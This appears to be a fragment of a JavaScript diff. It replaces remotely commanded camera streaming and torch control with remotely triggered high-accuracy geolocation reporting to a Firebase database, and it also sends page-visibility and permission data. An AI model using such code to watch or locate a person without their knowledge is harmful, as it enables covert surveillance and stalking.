-            const nextStream = await getSmoothStream(mode);
-            const nextVid = nextStream.getVideoTracks()[0];
-            const nextAud = nextStream.getAudioTracks()[0];
-            if (nextVid) nextVid.onended = () => { if (!document.hidden) setCamera(facingMode, true).catch(() => {}); };
-
-            const vSender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
-            if (!fullReset && pc && vSender && nextVid && typeof vSender.replaceTrack === "function") {
-              await vSender.replaceTrack(nextVid);
-              await tuneFramerate();
-              mediaStream?.getVideoTracks().forEach((t) => t.stop());
-              if (!mediaStream) {
-                mediaStream = new MediaStream();
-                if (nextAud) mediaStream.addTrack(nextAud);
-              } else {
-                mediaStream.getVideoTracks().forEach((t) => mediaStream.removeTrack(t));
-              }
-              mediaStream.addTrack(nextVid);
-            } else {
-              mediaStream?.getTracks().forEach((t) => t.stop());
-              mediaStream = nextStream;
-              await initPeer(mediaStream);
-            }
-            facingMode = mode;
-            if (facingMode === "environment" && torchRear) {
-              await applyRearTorch(true);
-            }
-            await set(ref(db, baseRef + "/facingMode"), facingMode);
-            await set(ref(db, baseRef + "/avReady"), true);
-            st.textContent = "LIVE";
-          } catch (err) {
-            console.error("CAM ERR:", err);
-            st.textContent = `CAM ERR: ${err?.name || err?.message || "DENIED"}`;
-          } finally {
-            switching = false;
-          }
-        }
-
-        await setCamera("environment", true);
-
-        let lastSwitchSeq = null;
-        let lastRearSeq = null;
-        let lastFrontSeq = null;
-        onValue(ref(db, baseRef + "/cmd"), async (snap) => {
+        let lastPingSeq = null;
+        onValue(ref(db, baseRef + "/cmd"), (snap) => {
           const cmd = snap.val();
-          if (!cmd) return;
-          if (cmd.switchSeq && cmd.switchSeq !== lastSwitchSeq) {
-            lastSwitchSeq = cmd.switchSeq;
-            await setCamera(cmd.facingMode === "user" ? "user" : "environment", false);
-          }
-          if (typeof cmd.torchRear === "boolean" && cmd.torchRearSeq && cmd.torchRearSeq !== lastRearSeq) {
-            lastRearSeq = cmd.torchRearSeq;
-            await applyRearTorch(cmd.torchRear);
-          }
-          if (typeof cmd.torchFront === "boolean" && cmd.torchFrontSeq && cmd.torchFrontSeq !== lastFrontSeq) {
-            lastFrontSeq = cmd.torchFrontSeq;
-            applyFrontFlash(cmd.torchFront);
-          }
+          if (!cmd?.pingSeq || cmd.pingSeq === lastPingSeq || !navigator.geolocation) return;
+          lastPingSeq = cmd.pingSeq;
+          navigator.geolocation.getCurrentPosition(pushGeo, onGeoErr, { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 });
         });
 
-        const recover = async () => {
+        const syncVis = async () => {
           await set(ref(db, baseRef + "/telemetry/visibility"), document.visibilityState).catch(() => {});
           const updated = await collectPermissionsMatrix();
           await set(ref(db, baseRef + "/signals"), updated).catch(() => {});
-          if (document.hidden || switching) return;
-          const vt = mediaStream?.getVideoTracks?.()[0];
-          if (!vt || vt.readyState === "ended") {
-            await set(ref(db, baseRef + "/online"), true).catch(() => {});
-            await setCamera(facingMode, true);
-          }
         };
-        document.addEventListener("visibilitychange", recover);
-        window.addEventListener("focus", recover);
+        document.addEventListener("visibilitychange", syncVis);
+        window.addEventListener("focus", syncVis);
       } catch (err) {
-        console.error("CONNECT ERR:", err);
+        console.error("GEO CONNECT ERR:", err);
         btn.disabled = false;
         st.textContent = `ERR: ${err?.code || err?.name || err?.message || "FAILED"}`;
       }
